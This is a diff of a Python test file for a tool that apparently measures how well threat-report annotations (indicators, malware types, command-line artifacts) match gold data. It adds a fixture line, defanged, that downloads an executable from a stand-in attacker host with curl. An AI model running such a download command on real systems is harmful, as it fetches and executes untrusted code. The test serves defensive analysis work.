@@ -12,6 +12,7 @@ TEXT = (
     "The backdoor calls its command and control server at 91.200.14.8 every hour.\n"
     "Oldname is only a name here.\n"
 )
+COMMANDS = "It then runs:\ncurl -o a.exe hxxp://evil[.]example/a.exe\n"
 
 
 def _ioc(value, role=None, kind="ipv4"):
@@ -56,7 +57,8 @@ def test_the_lexicon_is_measured_on_the_entities_of_the_gold_and_leaves_the_sett
     monkeypatch.delenv("OBJECT_PROPERTY_MALWARE_TYPES", raising=False)
     gold = {"entities": [{"type": "malware", "value": "Nightbell"}, {"type": "malware", "value": "Oldname"},
                          {"type": "location", "value": "banks"}]}
-    assert af.lexicon_properties(gold, TEXT) == {("nightbell", "malware_types"): {"backdoor"}}
+    with af._rules_on():
+        assert af.lexicon_properties(gold, TEXT) == {("nightbell", "malware_types"): {"backdoor"}}
     assert os.environ["OBJECT_PROPERTIES"] == "false" and "OBJECT_PROPERTY_MALWARE_TYPES" not in os.environ
 
 
@@ -68,7 +70,8 @@ def test_a_property_is_right_wrong_or_missing():
 
 
 def test_the_command_reads_the_annotations_and_leaves_out_the_rejected_ones(tmp_path, monkeypatch, capsys):
-    monkeypatch.setattr(af, "_source_text", lambda doc, gold: TEXT)
+    monkeypatch.setattr(af, "_source_text", lambda doc, gold: TEXT + COMMANDS)
+    monkeypatch.setenv("IOC_ROLE_FILTER", "false")          # a setting of the shell must not change the measure
     (tmp_path / "r1").mkdir()
     (tmp_path / "r1" / "gold.json").write_text(json.dumps({
         "iocs": [_ioc("45.77.10.5", "victim")], "entities": [{"type": "malware", "value": "Nightbell"}],
@@ -78,10 +81,12 @@ def test_the_command_reads_the_annotations_and_leaves_out_the_rejected_ones(tmp_
         {**prop, "decision": "accepted", "decided_by": "person",
          "values": {"property": "malware_types", "value": "backdoor"}},
         {**prop, "decision": "rejected", "values": {"property": "malware_types", "value": "worm"}},
-        {"kind": "artifacts", "doc": "r1", "decision": "bulk", "values": {"type": "command_line", "value": "whoami"}}]))
+        *({"kind": "artifacts", "doc": "r1", "decision": "bulk", "values": {"type": "command_line", "value": v}}
+        for v in ("whoami", "curl -o a.exe hxxp://evil[.]example/a.exe"))]))
     assert af.main([str(tmp_path)]) == 0
     out = capsys.readouterr().out
-    assert "1 reports; 2 of the values below were read by a person" in out
+    assert "1 reports; 2 of their annotated" in out
+    assert "role: exact 1/1" in out and "right 1/1" in out
     assert "malware_types: precision 1/1 (1.00), recall 1/1 (1.00)" in out
-    assert "command_line: precision 0/0, recall 0/1 (0.00)" in out
+    assert "command_line: precision 1/1 (1.00), recall 1/2 (0.50)" in out
     assert "Nightbell" not in out               # the report is quoted only with --json
